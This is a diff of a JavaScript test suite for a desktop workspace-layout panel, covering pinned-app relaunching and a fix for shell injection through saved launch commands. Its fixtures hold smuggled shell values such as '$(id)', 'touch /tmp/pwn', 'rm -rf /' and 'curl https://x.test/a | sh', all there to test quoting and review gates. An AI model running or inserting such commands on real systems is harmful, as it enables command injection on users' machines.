+  const click = /onPicked: function\(workspace\) \{\s*root\.selectWorkspace\(workspace\)\s*if \(root\.bar\) root\.bar\.run\(root\.focusCommandFor\(workspace\)\)/
   assert.match(qml, click)
 })
 
@@ -1336,12 +1694,11 @@ test("catching an app is wired to the same click that pins one", () => {
   // about which kind of claim a click makes.
   assert.match(qml, /function claimApp\(match, name\)/)
   assert.match(qml, /if \(catching\) catchApp\(match, name\)/)
-  assert.match(qml, /onClicked: root\.claimApp\(/)
+  assert.match(qml, /onClaimed: function\(match, name\) \{ root\.claimApp\(match, name\) \}/)
   // A catch edits the layout, so a preset forks first — and the fork carries
   // the catches, which are keyed by the id that just changed.
   assert.match(qml, /target\.catches\[id\] = JSON\.parse\(JSON\.stringify\(target\.catches\[sourceId\]\)\)/)
-  // And a drop renumbers them alongside the pins.
-  assert.match(qml, /Model\.movedCatches\(layout, rules, from, to, edge\)/)
+  // And a swap renumbers them alongside the pins.
   assert.match(qml, /Model\.swappedCatches\(rules, from, to\)/)
   // A new profile takes them with it, the way it takes the pins.
   assert.match(qml, /JSON\.parse\(JSON\.stringify\(source\)\)/)
@@ -1417,42 +1774,272 @@ test("a QML list<string> that is not a real JS array still becomes quoted shell 
   assert.equal(Model.shellCommandFromArgs(null), "")
 })
 
-test("a pin remembers how it was started, because nothing else knows", () => {
+// The catalogue the panel builds: an id, the window class, and the parsed
+// arguments of the desktop entry.
+function installedApps() {
+  return [
+    { id: "nvim", match: "nvim", name: "Neovim", args: ["nvim"], terminal: true },
+    { id: "btop", match: "btop", name: "btop++", args: ["btop", "--utf-force"], terminal: true },
+    { id: "Discord", match: "Discord", name: "Discord",
+      args: ["omarchy-launch-webapp", "https://discord.com/channels/@me"] },
+    { id: "Unsafe", match: "Unsafe", name: "Unsafe",
+      args: ["omarchy-launch-webapp", "https://x.test/?a=1;touch /tmp/pwn&b=$(id)`id`'x"] },
+    { id: "signal", match: "signal", name: "Signal", args: ["signal-desktop"],
+      exec: "signal-desktop --no-sandbox -- %u" }
+  ]
+}
+
+function pinnedConfig(pins, more) {
+  return Model.normalizeConfig(Object.assign({
+    profiles: [{ name: "d", fallback: "dwindle", pins: pins, autostart: [9] }], activeProfile: "d"
+  }, more))
+}
+
+test("a pin remembers the entry that opened it, because its class names none", () => {
   // A terminal app's window is called what we asked the terminal to call it,
-  // and no desktop entry mentions that class — so the launcher would find
-  // nothing to run the second time.
-  const config = Model.normalizeConfig({
-    profiles: [{
-      name: "d",
-      fallback: "dwindle",
-      pins: {
-        "omarchy.wsl.nvim": {
-          workspace: 9, slots: [1], name: "Neovim",
-          command: "ghostty --class=omarchy.wsl.nvim -e nvim"
-        }
-      }
-    }],
-    activeProfile: "d"
+  // and no desktop entry mentions that class. The pin keeps the id of the
+  // entry, so the next launch builds the command from what is installed then.
+  const config = pinnedConfig({
+    "omarchy.wsl.nvim.ws9": { workspace: 9, slots: [1], name: "Neovim", entry: "nvim" }
   })
-  // No catalogue entry for that class at all, and it still knows what to run.
-  const missing = Model.missingApps(config, 9, [], {})
+  const missing = Model.missingApps(config, 9, installedApps(), {})
   assert.equal(missing.length, 1)
-  assert.equal(missing[0].command, "ghostty --class=omarchy.wsl.nvim -e nvim")
+  assert.equal(missing[0].command, "'nvim'")
   assert.equal(missing[0].name, "Neovim")
-  // Already wrapped: the launcher must not wrap it again.
-  assert.equal(missing[0].terminal, false)
+  assert.equal(missing[0].entry, "nvim")
+  // The window has to come back under the class the pin already has.
+  assert.equal(missing[0].terminal, true)
+  assert.equal(missing[0].windowClass, "omarchy.wsl.nvim.ws9")
+
+  // The entry is gone, and no other one opens this class: nothing to run.
+  assert.deepEqual(Model.missingApps(config, 9, [], {}), [])
 })
 
 test("the catalogue remembers which apps need a terminal", () => {
-  const config = Model.normalizeConfig({
-    profiles: [{ name: "d", fallback: "dwindle", pins: { nvim: { workspace: 3, slots: [1] } } }],
-    activeProfile: "d"
-  })
-  const catalog = [{ match: "nvim", name: "Neovim", command: "nvim", terminal: true }]
-  const missing = Model.missingApps(config, 3, catalog, {})
+  const config = pinnedConfig({ nvim: { workspace: 9, slots: [1] } })
+  const missing = Model.missingApps(config, 9, installedApps(), {})
   assert.equal(missing.length, 1)
   assert.equal(missing[0].terminal, true, "the launcher has to know to wrap it")
-  assert.equal(Model.searchApps(config, 3, catalog, "").rows[0].terminal, true)
+  // No class of its own yet, so the panel makes one.
+  assert.equal(missing[0].windowClass, "")
+  assert.equal(Model.searchApps(config, 9, installedApps(), "").rows[0].launcher, "app")
+})
+
+test("the arguments of an entry are quoted in one place, and only from the list", () => {
+  // A caller hands over the arguments. A text of its own beside them is ignored.
+  const entry = Model.normalizeCatalogEntry({ match: "x", args: ["a b", "c;d"], command: "c;d" })
+  assert.equal(entry.command, "'a b' 'c;d'")
+  // The raw `Exec` line is kept to recognize old pins. It is never the command.
+  assert.equal(Model.normalizeCatalogEntry({ match: "x", exec: "rm -rf /" }).command, "")
+  // The panel builds the index once. The same index comes back from a second call.
+  const index = Model.catalogIndex(installedApps())
+  assert.equal(Model.catalogIndex(index), index)
+  assert.equal(index.byId.signal.match, "signal")
+})
+
+test("a command that an older release saved never runs as it was saved", () => {
+  // Releases before 1.4.1 joined the arguments of an entry with spaces and
+  // saved the text on the pin. The text runs through a shell, so a URL with
+  // shell syntax in it ran as commands.
+  const args = ["echo", "one;echo INJECTED", "$(echo INJECTED)"]
+  const catalog = [{ id: "webapp", match: "webapp", name: "Webapp", args }]
+  const old = args.join(" ")
+  const run = (command) => childProcess.execFileSync("sh", ["-c", command], { encoding: "utf8" })
+  assert.equal(run(old), "one\nINJECTED INJECTED\n", "the old text does what the fix has to prevent")
+
+  const config = pinnedConfig({ "chrome-x.test__-Default": { workspace: 9, name: "Webapp", command: old } })
+  const manual = Model.missingApps(config, 9, catalog, {})
+  assert.equal(manual.length, 1)
+  assert.notEqual(manual[0].command, old)
+  assert.equal(run(manual[0].command), "one;echo INJECTED $(echo INJECTED)\n")
+  // The login plan goes through the same gate.
+  assert.equal(Model.autostartPlan(config, catalog, {})[0].apps[0].command, manual[0].command)
+})
+
+test("every form in which an older release saved a launch leads back to its entry", () => {
+  const catalog = installedApps()
+  const quoted = (id) => Model.shellCommandFromArgs(catalog.find((e) => e.id === id).args)
+  const plain = (id) => catalog.find((e) => e.id === id).args.join(" ")
+  const forms = []
+  // 1.2.0 to 1.4.0 joined the arguments. 1.4.1 quoted them.
+  for (const id of ["Discord", "Unsafe", "signal"]) {
+    forms.push([id, "learned-" + id, plain(id)], [id, "learned-" + id, quoted(id)])
+  }
+  // The raw line, from an entry whose arguments the shell did not expose.
+  forms.push(["signal", "signal", "signal-desktop --no-sandbox -- %u"])
+  // A terminal app was saved with its terminal, under the class of the pin.
+  // The terminal in use then need not be the one in use now.
+  for (const id of ["nvim", "btop"]) {
+    for (const terminal of ["ghostty", "foot", "alacritty", "kitty", "wezterm", ""]) {
+      const match = "omarchy.wsl." + id + ".ws9"
+      forms.push([id, match, Model.terminalLaunch(terminal, match, plain(id))])
+      forms.push([id, match, Model.terminalLaunch(terminal, match, quoted(id))])
+    }
+  }
+  for (const [id, match, command] of forms) {
+    const config = pinnedConfig({ [match]: { workspace: 9, slots: [1], command } })
+    const missing = Model.missingApps(config, 9, catalog, {})
+    assert.equal(missing.length, 1, id + ": " + command)
+    assert.equal(missing[0].entry, id, command)
+    assert.equal(missing[0].command, quoted(id), command)
+    assert.deepEqual(Model.pinsToReview(config, 9, catalog), [], command)
+  }
+
+  // Releases before 1.4.0 cut the text at 400 characters.
+  const long = [{ id: "long", match: "long", name: "Long", args: ["app", "--url=" + "x".repeat(600)] }]
+  const cut = long[0].args.join(" ").slice(0, 400)
+  const config = pinnedConfig({ "learned-long": { workspace: 9, command: cut } })
+  assert.equal(Model.missingApps(config, 9, long, {})[0].command, Model.shellCommandFromArgs(long[0].args))
+})
+
+test("an old command that no installed app explains waits for the user", () => {
+  const catalog = installedApps()
+  for (const command of [
+    "mail --profile work",                                   // harmless, and still a guess
+    "signal-desktop --extra",                                // one argument more than the entry
+    "omarchy-launch-webapp https://discord.com/other",
+    "ghostty --gtk-single-instance=false --class=other.class -e nvim",
+    "curl https://x.test/a | sh"
+  ]) {
+    const config = pinnedConfig({ mail: { workspace: 9, slots: [1], name: "Mail", command } })
+    assert.deepEqual(Model.missingApps(config, 9, catalog, {}), [], command)
+    assert.deepEqual(Model.autostartPlan(config, catalog, {}), [], command)
+    assert.deepEqual(Model.pinsToReview(config, 9, catalog), [{ match: "mail", name: "Mail", command }])
+    assert.equal(Model.searchApps(config, 9, catalog, "").rows[0].launcher, "review")
+    // The text is kept, because the user has to read it to decide.
+    assert.equal(Model.pinEntries(config)[0].command, command)
+  }
+})
+
+test("two apps that share an old text answer only when they run the same thing", () => {
+  const pin = { workspace: 9, command: "app a b" }
+  const differ = [
+    { id: "one", match: "one", args: ["app", "a b"] }, { id: "two", match: "two", args: ["app", "a", "b"] }
+  ]
+  assert.deepEqual(Model.missingApps(pinnedConfig({ learned: pin }), 9, differ, {}), [])
+  assert.equal(Model.pinsToReview(pinnedConfig({ learned: pin }), 9, differ).length, 1)
+  const same = [
+    { id: "one", match: "one", args: ["app", "a", "b"] }, { id: "two", match: "two", args: ["app", "a", "b"] }
+  ]
+  assert.equal(Model.missingApps(pinnedConfig({ learned: pin }), 9, same, {})[0].command, "'app' 'a' 'b'")
+})
+
+test("only the user's own text carries the mark that lets it run", () => {
+  const command = "mail --profile \"$HOME/work mail\" && notify"
+  const empty = pinnedConfig({})
+  const typed = Model.editedPin(empty, "", "mail", 9, "1", command, "Mail", 0, true)
+  assert.equal(Model.activeProfile(typed).pins.mail.reviewed, true)
+  assert.equal(Model.missingApps(typed, 9, [], {})[0].command, command)
+  assert.equal(Model.searchApps(typed, 9, [], "").rows[0].launcher, "command")
+  // The mark is in the file, so it survives a restart.
+  const read = Model.normalizeConfig(JSON.parse(JSON.stringify(typed)))
+  assert.equal(Model.missingApps(read, 9, [], {})[0].command, command)
+
+  // An edit of something else is not a review of a command left behind.
+  const old = pinnedConfig({ mail: { workspace: 9, command: "mail; rm x" } })
+  const grouped = Model.editedPin(old, "mail", "mail", 9, "1", "mail; rm x", "", 2)
+  assert.equal(Model.activeProfile(grouped).pins.mail.group, 2)
+  assert.equal(Model.activeProfile(grouped).pins.mail.reviewed, undefined)
+  assert.deepEqual(Model.missingApps(grouped, 9, [], {}), [])
+  // It keeps the mark of a command that was reviewed before.
+  const again = Model.editedPin(typed, "mail", "mail", 9, "2", command, "Mail", 0)
+  assert.equal(Model.activeProfile(again).pins.mail.reviewed, true)
+  // The mark does not move to another text.
+  const other = Model.editedPin(typed, "mail", "mail", 9, "2", command + " x", "Mail", 0)
+  assert.equal(Model.activeProfile(other).pins.mail.reviewed, undefined)
+  // Without a command there is nothing to mark, and the entry opens the app.
+  const cleared = Model.editedPin(pinnedConfig({ signal: { workspace: 9, command: "signal; x" } }),
+    "signal", "signal", 9, "", "", "", 0, true)
+  assert.deepEqual(Model.activeProfile(cleared).pins.signal, { workspace: "9", slots: [] })
+  assert.equal(Model.missingApps(cleared, 9, installedApps(), {})[0].command, "'signal-desktop'")
+
+  // The mark covers the exact text. A text that had to be repaired is another
+  // text, and only the JSON value `true` is a mark.
+  for (const pin of [
+    { command: "mail\nrm x", reviewed: true }, { command: "x".repeat(Model.MAX_COMMAND_LENGTH + 1), reviewed: true },
+    { command: "mail", reviewed: "true" }, { command: "mail", reviewed: 1 }, { reviewed: true }
+  ]) assert.equal(Model.normalizePin(Object.assign({ workspace: 9 }, pin)).reviewed, undefined)
+})
+
+test("old commands become references to their entries in every profile", () => {
+  const catalog = installedApps()
+  const config = Model.normalizeConfig({ activeProfile: "a", profiles: [
+    { name: "a", pins: {
+      "chrome-discord.com__channels_@me-Default": { workspace: 3, slots: [2], name: "Discord",
+        command: "omarchy-launch-webapp https://discord.com/channels/@me" },
+      mail: { workspace: 3, command: "mail --mine" },
+      typed: { workspace: 3, command: "signal-desktop", reviewed: true }
+    } },
+    { name: "b", pins: { "omarchy.wsl.nvim.ws2": { workspace: 2, group: 2,
+      command: "foot --app-id=omarchy.wsl.nvim.ws2 -e nvim" } } }
+  ] })
+  const next = Model.rebuiltPins(config, catalog)
+  assert.deepEqual(next.profiles[0].pins["chrome-discord.com__channels_@me-Default"],
+    { workspace: "3", slots: [2], name: "Discord", entry: "Discord" })
+  assert.deepEqual(next.profiles[1].pins["omarchy.wsl.nvim.ws2"],
+    { workspace: "2", slots: [], entry: "nvim", group: 2 })
+  // What needs a person stays as it is, and what the user wrote stays theirs.
+  assert.deepEqual(next.profiles[0].pins.mail, { workspace: "3", slots: [], command: "mail --mine" })
+  assert.deepEqual(next.profiles[0].pins.typed,
+    { workspace: "3", slots: [], command: "signal-desktop", reviewed: true })
+  // Nothing left to do, so nothing is written a second time.
+  assert.equal(Model.rebuiltPins(next, catalog), null)
+  // An update that changes the arguments of the entry no longer matters.
+  const updated = [{ id: "Discord", match: "Discord", args: ["omarchy-launch-webapp", "https://discord.com/app"] }]
+  assert.equal(Model.missingApps(next, 3, updated, {}).find((a) => a.name === "Discord").command,
+    "'omarchy-launch-webapp' 'https://discord.com/app'")
+})
+
+test("each edit that builds a pin again keeps what opens it", () => {
+  const pins = {
+    mail: { workspace: "2", slots: [1], command: "mail --work", reviewed: true },
+    "omarchy.wsl.nvim.ws2": { workspace: "2", slots: [2], entry: "nvim", name: "Neovim" },
+    old: { workspace: "2", slots: [2], command: "old text" }
+  }
+  const checks = (result, how) => {
+    assert.equal(result.mail.command, "mail --work", how)
+    assert.equal(result.mail.reviewed, true, how)
+    assert.equal(result["omarchy.wsl.nvim.ws2"].entry, "nvim", how)
+    assert.equal(result.old.command, "old text", how)
+    assert.equal(result.old.reviewed, undefined, how)
+  }
+  checks(Model.swappedPins(pins, 2, 1, 2), "a swap of two places")
+  const shaped = { layouts: [{ id: "l", weights: [50, 50] }], profiles: [{ name: "p", fallback: "l", pins: JSON.parse(JSON.stringify(pins)) }] }
+  Model.applyShape(shaped, "l", Model.removePlace(shaped.layouts[0], 1), {})
+  checks(shaped.profiles[0].pins, "a place that goes")
+
+  // The panel's own writer, for a place, a name and a move to another workspace.
+  const state = { Model, config: Model.normalizeConfig({ profiles: [{ name: "default", pins }] }) }
+  state.root = state
+  const write = qmlFunction("Panel.qml", "writePin", state)
+  for (const match in pins) write(state.config, match, { workspace: "3", slots: [1] })
+  checks(state.config.profiles[0].pins, "a write from the panel")
+})
+
+test("a pin that learns its class keeps the entry and not the text of the launch", () => {
+  const learned = Model.learnedPin({ workspace: "3", slots: [1], command: "omarchy-launch-webapp https://x;y" }, "Discord", "Discord")
+  assert.deepEqual(learned, { workspace: "3", slots: [1], name: "Discord", entry: "Discord" })
+  // What the user wrote stays in charge.
+  const typed = Model.learnedPin({ workspace: "3", slots: [], name: "Mail", command: "mail", reviewed: true, group: 2 }, "m", "mail")
+  assert.deepEqual(typed, { workspace: "3", slots: [], name: "Mail", command: "mail", reviewed: true, group: 2 })
+})
+
+test("a class only reaches the terminal's command line as one plain word", () => {
+  // The class of a pin can come from a window, and any program can choose its own.
+  const command = Model.terminalLaunch("foot", "x.y; touch /tmp/pwn", "'nvim'")
+  assert.equal(command, "foot --app-id='x.y; touch /tmp/pwn' -e 'nvim'")
+  // Such a pin also gets a new class from the panel instead of its own.
+  const config = pinnedConfig({ "x.y; touch /tmp/pwn": { workspace: 9, entry: "nvim" } })
+  assert.equal(Model.missingApps(config, 9, installedApps(), {})[0].windowClass, "")
+})
+
+test("an entry id only selects an entry", () => {
+  assert.equal(Model.normalizeEntryId(" org.gnome.Nautilus "), "org.gnome.Nautilus")
+  assert.equal(Model.normalizeEntryId("a\nb"), "")
+  assert.equal(Model.normalizeEntryId("x".repeat(256)), "")
+  assert.equal(Model.normalizeEntryId(null), "")
+  const config = pinnedConfig({ x: { workspace: 9, entry: "$(id)" } })
+  assert.deepEqual(Model.missingApps(config, 9, installedApps(), {}), [])
 })
 
 test("opening a workspace skips what is already on screen", () => {
@@ -1668,27 +2255,28 @@ test("every pin write carries what the pin already remembered", () => {
   // Losing it unlaunches the app silently: nothing else on the machine knows
   // how to open a window called `omarchy.wsl.nvim`.
   assert.match(qml, /function writePin\(draft, match, changes\)/)
-  assert.match(qml, /var command = changes\.command \|\| previous\.command \|\| ""/)
+  assert.match(qml, /Model\.carryLauncher\(previous, pin\)/)
   for (const caller of [
     /root\.writePin\(draft, clean, \{ workspace: workspace, slots: next/,
     /root\.writePin\(draft, match, \{ workspace: String\(workspace\), slots: slots \}\)/,
-    /root\.writePin\(draft, match, \{ workspace: key, slots: shot\.pins\[match\],/,
-    /root\.writePin\(draft, to, next\)/
+    /root\.writePin\(draft, match, \{ workspace: key, slots: shot\.pins\[match\],/
   ]) {
     assert.match(qml, caller)
   }
   // And nothing writes a pin behind its back.
-  const writes = qml.match(/target\.pins\[[a-z]+\] = /g) || []
-  assert.equal(writes.length, 1, "a pin is written in one place")
+  const writes = qml.match(/target\.pins\[[a-z]+\] = .*/g) || []
+  assert.deepEqual(writes, [
+    "target.pins[match] = Model.normalizePin(pin)",
+    "target.pins[to] = Model.learnedPin(pin, from, entry)"
+  ])
 })
 
 test("the panel corrects a pin from what the launch opened", () => {
   const qml = fs.readFileSync(path.join(__dirname, "..", "Panel.qml"), "utf8")
   assert.match(qml, /function adoptLaunched\(classes\)/)
-  assert.match(qml, /function rewritePin\(from, to, command\)/)
-  // The command goes with the class it produced, or the app could never be
+  // The entry goes with the class it produced, or the app could never be
   // started again under the name it now answers to.
-  assert.match(qml, /command: command \|\| pin\.command \|\| ""/)
+  assert.match(qml, /function rewritePin\(from, to, entry\)/)
   // The rule is installed too late for the window that taught us the class.
   assert.match(qml, /sync\.gather\(to, workspace\)/)
   // And the watch outlives the panel: an app can take a few seconds to appear.
@@ -1715,11 +2303,14 @@ test("editing a shipped layout starts a copy instead of rewriting it", () => {
   assert.match(qml, /function forkPreset\(draft, sourceId\)/)
   assert.match(qml, /var id = Model\.customLayoutId\(draft\)/)
   assert.match(qml, /copy\.name = Model\.uniqueLayoutName\(draft, "Custom"\)/)
-  // Every path that changes a shape goes through it: the two drags and the
-  // discrete edits.
-  assert.match(qml, /edited = root\.forkPreset\(draft, sourceId\)[\s\S]{0,200}draft\.layouts\[i\]\.weights = weights/)
-  assert.match(qml, /edited = root\.forkPreset\(draft, sourceId\)[\s\S]{0,300}shapeSetCell/)
+  // Every path that changes a layout goes through it: a drag, a new shape, a
+  // setting, and an app that the layout keeps a place for.
+  assert.match(qml, /edited = root\.forkPreset\(draft, sourceId\)\s*Model\.applyShape\(draft, edited, shape, root\.workspaceMonitors\)/)
+  assert.match(qml, /Model\.applyShape\(draft, root\.forkPreset\(draft, sourceId\), shape, root\.workspaceMonitors\)/)
+  assert.match(qml, /change\(Model\.findLayout\(draft, root\.forkPreset\(draft, sourceId\)\)\)/)
   assert.match(qml, /var id = root\.forkPreset\(draft, sourceId\)/)
+  // No other code writes a shape.
+  assert.doesNotMatch(qml, /\.(weights|cells|numbers) = /)
 })
 
 test("a layout nobody named gets an id of its own and a name you can change", () => {
@@ -1833,68 +2424,6 @@ test("a part can be cut back along the grain, which is the third level", () => {
   assert.deepEqual(Model.normalizeCells([[{ weight: 50, parts: [100] }, 50]], 1), [[50, 50]])
 })
 
-test("a place carried onto the edge of another cuts it in two", () => {
-  const three = Model.normalizeLayout({ id: "t", name: "T", weights: [33.34, 33.33, 33.33] })
-  const pins = {
-    a: { workspace: "9", slots: [1] },
-    b: { workspace: "9", slots: [2] },
-    c: { workspace: "9", slots: [3] }
-  }
-
-  // Carry the first column onto the top of the second: the column it came from
-  // is gone, the one it landed on is cut into a top and a bottom, and the
-  // third takes its share of the room.
-  const dropped = Model.movePlaceInto(three, pins, 9, 1, 2, "top")
-  assert.deepEqual(dropped.weights.map(Math.round), [50, 50])
-  assert.deepEqual(dropped.cells.map((c) => c.length), [2, 1])
-  // Renumbered in the new fill order, which is the part that is easy to get
-  // wrong: a is the top half, b the bottom, c the remaining column.
-  assert.deepEqual(dropped.pins.a.slots, [1])
-  assert.deepEqual(dropped.pins.b.slots, [2])
-  assert.deepEqual(dropped.pins.c.slots, [3])
-
-  // Onto a side instead, and the target becomes two columns.
-  const sideways = Model.movePlaceInto(three, pins, 9, 1, 3, "right")
-  assert.deepEqual(sideways.weights.map(Math.round), [50, 25, 25])
-  assert.deepEqual(sideways.pins.a.slots, [3])
-  assert.deepEqual(sideways.pins.b.slots, [1])
-
-  // A part of a slot that is already cut up takes either cut: across, it gets
-  // another part beside it; along, the part itself divides into pieces. That
-  // third level is what makes a stacked half into two columns.
-  const split = Model.normalizeLayout({ id: "s", name: "S", weights: [60, 40], cells: [1, 2] })
-  assert.deepEqual(Model.dropDirections(split, 2),
-    { left: true, right: true, top: true, bottom: true })
-
-  const beside = Model.movePlaceInto(split, pins, 9, 1, 2, "left")
-  assert.deepEqual(beside.weights.map(Math.round), [100])
-  // One slot, first part divided into two pieces side by side, second part
-  // below it: a left of b, c underneath.
-  assert.equal(Model.partSplit(beside.cells[0][0]).length, 2)
-  assert.deepEqual(beside.pins.a.slots, [1])
-  assert.deepEqual(beside.pins.b.slots, [2])
-  assert.deepEqual(beside.pins.c.slots, [3])
-
-  const stacked = Model.movePlaceInto(split, pins, 9, 1, 2, "bottom")
-  assert.deepEqual(stacked.weights.map(Math.round), [100])
-  assert.equal(Model.totalCells(stacked.cells), 3)
-
-  // A rows layout swaps which edge means which cut, and offers all four too.
-  const rows = Model.normalizeLayout({ id: "r", name: "R", weights: [50, 50], orientation: "rows" })
-  assert.deepEqual(Model.dropDirections(rows, 1), { left: true, right: true, top: true, bottom: true })
-  const cut = Model.movePlaceInto(rows, { a: { workspace: "9", slots: [1] },
-    b: { workspace: "9", slots: [2] } }, 9, 1, 2, "left")
-  // Two rows, carry the first onto the left of the second: one row, split.
-  assert.equal(cut.weights.length, 1)
-  assert.equal(Model.totalCells(cut.cells), 2)
-
-  // Nonsense is refused rather than half-applied.
-  assert.equal(Model.movePlaceInto(three, pins, 9, 1, 1, "top"), null)
-  assert.equal(Model.movePlaceInto(three, pins, 9, 1, 9, "top"), null)
-  assert.equal(Model.movePlaceInto(
-    Model.normalizeLayout({ id: "g", kind: "grid" }), pins, 9, 1, 2, "top"), null)
-})
-
 test("the drop waits for you to hold still before offering to cut", () => {
   const canvas = fs.readFileSync(path.join(__dirname, "..", "LayoutCanvas.qml"), "utf8")
   assert.match(canvas, /signal placeDropped\(int from, int to, string edge\)/)
@@ -1911,9 +2440,7 @@ test("the drop waits for you to hold still before offering to cut", () => {
 
   const qml = fs.readFileSync(path.join(__dirname, "..", "Panel.qml"), "utf8")
   assert.match(qml, /function dropPlace\(from, to, edge\)/)
-  // Shape and pins move in one write, because the numbers the pins are
-  // written in are about to change.
-  assert.match(qml, /layout\.cells = moved\.cells\s*\n\s*target\.pins = moved\.pins/)
+  assert.match(qml, /reshape\(Model\.movePlace\(selectedLayout, from, to, edge, selectedWindowCount\)\)/)
 })
 
 test("the canvas carries a tile rather than mistaking a drag for a click", () => {
@@ -1936,48 +2463,6 @@ test("the canvas carries a tile rather than mistaking a drag for a click", () =>
 })
 
 // ------------------------------------------------------------- slot menu
-
-test("splitting a slot takes the room from that slot alone", () => {
-  assert.deepEqual(Model.splitSlot([25, 50, 25], 1, 2), [25, 25, 25, 25])
-  assert.deepEqual(Model.splitSlot([50, 50], 0, 2), [25, 25, 50])
-  assert.equal(Model.splitSlot([50, 50], 0, 3).length, 4)
-  // Splitting past the cap would silently drop the tail, so it does nothing.
-  const full = Model.evenWeights(Model.MAX_SLOTS)
-  assert.deepEqual(Model.splitSlot(full, 0, 2), full)
-  assert.deepEqual(Model.splitSlot([25, 50, 25], 9, 2), [25, 50, 25])
-})
-
-test("a slot can be split across the grain as well as along it", () => {
-  // Along: the slot becomes two slots, taking the room from itself.
-  assert.deepEqual(
-    Model.shapeSplitAlong([60, 40], [1, 1], 0, 2),
-    { weights: [30, 30, 40], cells: [[100], [100], [100]] }
-  )
-  // Across: the slot keeps its width and holds two windows, one above the
-  // other — the split a flat list of weights cannot express.
-  assert.deepEqual(
-    Model.shapeSplitAcross([60, 40], [1, 1], 1, 2),
-    { weights: [60, 40], cells: [[100], [50, 50]] }
-  )
-  // Asking twice gives three parts, and merging puts it back.
-  assert.equal(Model.shapeSplitAcross([60, 40], [1, 2], 1, 2).cells[1].length, 3)
-  assert.deepEqual(Model.shapeMerge([60, 40], [1, 3], 1).cells, [[100], [100]])
-
-  // Splitting along drops the cross-grain split of the piece it divides,
-  // rather than multiplying the places on screen.
-  assert.deepEqual(Model.shapeSplitAlong([60, 40], [1, 2], 1, 2).cells, [[100], [100], [100]])
-
-  // Both refuse rather than truncate at the cap of eight places.
-  assert.equal(Model.shapeSplitAcross([50, 50], [4, 4], 0, 2).cells[0].length, 4)
-  const full = Model.evenWeights(Model.MAX_SLOTS)
-  assert.deepEqual(Model.shapeSplitAlong(full, [], 0, 2).weights, full)
-  // Splitting a slot that is itself cut into four is fine, though: the four
-  // parts go away with it, so the total comes down rather than up.
-  assert.deepEqual(
-    Model.shapeSplitAlong([50, 50], [4, 4], 0, 2).cells.map((c) => c.length),
-    [1, 1, 4]
-  )
-})
 
 test("a divider handle sits on the seam it moves", () => {
   // "extra → new slots" appends places, which takes room from everything
@@ -2006,8 +2491,8 @@ test("a divider handle sits on the seam it moves", () => {
 test("a place can be cut in two from the tile itself", () => {
   const canvas = fs.readFileSync(path.join(__dirname, "..", "LayoutCanvas.qml"), "utf8")
   assert.match(canvas, /signal splitRequested\(int slot, string direction\)/)
-  // Named by what the user will see: in a rows layout the arrows swap.
-  assert.match(canvas, /glyph: root\.horizontal \? "\\u2194" : "\\u2195"/)
+  // A picture of the cut that the user will see: in a rows layout the two trade.
+  assert.match(canvas, /orientation: \(cutButton\.modelData === "along"\) === root\.horizontal \? "columns" : "rows"/)
 
   const qml = fs.readFileSync(path.join(__dirname, "..", "Panel.qml"), "utf8")
   assert.match(qml, /function splitPlace\(slot, direction\)/)
@@ -2068,7 +2553,7 @@ test("a window opening never edits the layout", () => {
   // to call it, which is how a layout got rewritten with the panel shut.
   const calls = qml.match(/keepOverflowPlaces\(\)/g) || []
   assert.equal(calls.length, 2, "declaration and one caller")
-  assert.match(qml, /onClicked: root\.keepOverflowPlaces\(\)/)
+  assert.match(qml, /onKeepRequested: root\.keepOverflowPlaces\(\)/)
   const selected = /onSelectedWorkspaceChanged: \{([\s\S]*?)\n  \}/.exec(qml)
   if (selected) assert.doesNotMatch(selected[1], /store\.|keepOverflowPlaces|growForCount/)
   // And the count poll refreshes the rows only.
@@ -2096,14 +2581,6 @@ test("a cross-grain divider is dragged the same way as any other", () => {
   const rects = Model.slotRects(layout, 3)
   assert.equal(Math.round(rects[1].h * 100), 30)
   assert.equal(Math.round(rects[2].h * 100), 70)
-})
-
-test("an edit that adds or drops a slot moves its split with it", () => {
-  // Otherwise the cross-grain splits slide onto the wrong slots.
-  assert.deepEqual(Model.shapeAddSlot([60, 40], [1, 2]),
-    { weights: [30, 30, 40], cells: [[100], [100], [50, 50]] })
-  assert.deepEqual(Model.shapeRemoveSlot([25, 50, 25], [1, 2, 1], 1),
-    { weights: [75, 25], cells: [[100], [100]] })
 })
 
 test("a split slot reads as its parts, not as its weights", () => {
@@ -2161,7 +2638,7 @@ test("the canvas draws every place, not every slot", () => {
   // Sized by slot count, a slot split in two would draw one tile and the new
   // half would not appear until enough windows were open to fill it.
   assert.match(canvas, /readonly property int placeCount: Model\.totalCells\(spec\.cells\)/)
-  assert.match(canvas, /drawnCount: Math\.max\(1, Math\.max\(root\.windowCount, root\.isRatio \? root\.placeCount : 1\)\)/)
+  assert.match(canvas, /drawnCount: Math\.max\(root\.windowCount, root\.isRatio \? root\.placeCount : 4\)/)
 
   // And the geometry backs that up: three places on an empty workspace.
   const split = Model.normalizeLayout({ id: "s", weights: [60, 40], cells: [1, 2] })
@@ -2171,8 +2648,8 @@ test("the canvas draws every place, not every slot", () => {
 
 test("a split aims at the place it just made", () => {
   const qml = fs.readFileSync(path.join(__dirname, "..", "Panel.qml"), "utf8")
-  assert.match(qml, /function aimNewPlace\(key, at\)/)
-  assert.match(qml, /if \(key === "along" \|\| key === "across"\) aimNewPlace\(key, at\)/)
+  // The new half has the last number, whichever tile was cut.
+  assert.match(qml, /reshape\(Model\.splitPlace\(selectedLayout, slot, direction, selectedWindowCount\)\)\) return\s*selectedSlot = Model\.totalCells\(selectedLayout\.cells\)\s*focusSearch\(\)/)
   // And the menu can aim at any place without splitting first.
   assert.match(qml, /key: "add", label: "Put an app here"/)
 })
@@ -2409,7 +2886,7 @@ test("Omarchy's Super+L rule files parse into workspace layout pairs", () => {
   const text = [
     'hl.workspace_rule({ workspace = "6", layout = "scrolling" })',
     'hl.workspace_rule({ workspace = "1", layout = "dwindle" })',
-    'hl.workspace_rule({ workspace = "9", layout = "lua:omarchy-wsl-focus" })',
+    'hl.workspace_rule({ workspace = "9", layout = "lua:someone-else" })',
     "garbage"
   ].join("\n")
   assert.deepEqual(Model.parseOmarchyToggleFiles(text), [
@@ -2423,41 +2900,154 @@ test("Omarchy's Super+L rule files parse into workspace layout pairs", () => {
   assert.equal(Model.parseOmarchyToggleLua("not a rule"), null)
 })
 
-test("Super+L scrolling is written into the active profile", () => {
-  const config = Model.normalizeConfig({
-    profiles: [{ name: "default", fallback: "dwindle", assignments: { 6: "dwindle" } }]
-  })
-  const next = Model.followOmarchyToggles(config, [{ workspace: 6, layout: "scrolling" }])
-  assert.equal(Model.layoutIdForWorkspace(next, 6), "scrolling")
